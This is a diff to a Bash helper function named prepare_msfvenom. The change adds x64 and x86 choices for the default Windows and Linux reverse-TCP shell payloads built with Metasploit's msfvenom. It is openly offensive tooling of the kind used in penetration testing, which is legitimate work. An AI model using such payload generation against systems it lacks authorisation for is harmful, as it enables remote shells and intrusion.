@@ -55,14 +55,28 @@ prepare_msfvenom() {
         echo "Payload platform not specified. Using default: $payload_platform"
     fi
     if [[ $payload_platform == "windows" ]] && [[ -z $payload_type ]]; then
-        payload_type="windows/x64/shell_reverse_tcp"
+        if [[ -z $target_architecture ]] || [[ "$target_architecture" == "x64" ]]; then
+            payload_type="windows/x64/shell_reverse_tcp"
+        elif [[ "$target_architecture" == "x86" ]]; then
+            payload_type="windows/shell_reverse_tcp"
+        else
+            echo "Invalid target architecture for Windows payload: $target_architecture"
+            return 1
+        fi        
     fi
     if [[ $payload_platform == "windows" ]] && [[ -z $payload_format ]]; then
         payload_format=exe
         echo "Payload format not specified. Using default: $payload_format"
     fi    
     if [[ $payload_platform == "linux" ]] && [[ -z $payload_type ]]; then
-        payload_type="linux/x64/shell_reverse_tcp"
+        if [[ -z $target_architecture ]] || [[ "$target_architecture" == "x64" ]]; then
+            payload_type="linux/x64/shell_reverse_tcp"
+        elif [[ "$target_architecture" == "x86" ]]; then
+            payload_type="linux/shell_reverse_tcp"
+        else
+            echo "Invalid target architecture for Linux payload: $target_architecture"
+            return 1
+        fi
     fi
     if [[ $payload_platform == "linux" ]] && [[ -z $payload_format ]]; then
         payload_format=c
